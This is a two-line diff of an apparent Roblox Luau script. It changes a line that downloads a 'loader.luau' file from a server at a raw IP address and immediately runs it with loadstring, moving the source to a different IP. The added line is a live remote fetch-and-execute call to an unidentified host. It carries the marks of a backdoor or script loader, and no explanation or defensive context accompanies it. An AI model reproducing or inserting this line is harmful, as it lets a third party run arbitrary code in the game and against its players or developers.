@@ -1,2 +1,2 @@
 ID="f9147ea7-da5b-4b6a-a15d-6fa2cc9417c8";
-loadstring(game:HttpGet("http://5.129.235.74:3910/cdn/loader.luau"))()
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
